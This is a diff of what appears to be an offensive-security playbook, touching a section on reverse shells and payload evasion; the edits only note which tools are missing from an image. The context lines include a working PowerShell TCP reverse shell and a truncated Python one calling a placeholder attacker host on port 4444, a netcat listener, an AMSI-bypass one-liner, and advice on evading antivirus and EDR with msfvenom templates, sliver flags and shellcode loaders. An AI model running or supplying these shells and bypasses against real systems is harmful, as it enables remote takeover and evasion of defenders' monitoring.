@@ -35,7 +35,7 @@ python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("ATTACKER",
 powershell -nop -w hidden -c "$c=New-Object Net.Sockets.TCPClient('ATTACKER',4444);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$r2=$r+'PS '+(pwd).Path+'> ';$sb=([text.encoding]::ASCII).GetBytes($r2);$s.Write($sb,0,$sb.Length);$s.Flush()};$c.Close()"
 ```
 
-Listener: `nc -lvnp 4444`, or `rlwrap nc -lvnp 4444` for history.
+Listener: `nc -lvnp 4444` (rlwrap is not in the image; no line editing, that is fine).
 
 ## Phase 3: msfvenom when a format is needed
 
@@ -64,7 +64,7 @@ sleep 5; msfconsole -q -x "sessions -l"
 
 - Encoders are weak against modern AV; use them for bad-character avoidance, not as the primary evasion
 - Better: stageless + a custom template (`-x /path/legit.exe -k`), or a signed binary proxy
-- Best for Windows: sliver's `--canary`/`-- evasion` flags, or a loader (donut, `sRDI`) around shellcode
+- Best for Windows: sliver's `--canary`/`-- evasion` flags, or a loader (donut, `sRDI` — neither is in the image, build the loader on a Windows host) around shellcode
 - AMSI: `[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)`
 - PowerShell logging: `-nop -w hidden -enc <base64>` for the initial call only; long base64 is itself a signature
 - Check the result against the target's EDR, not against VirusTotal alone
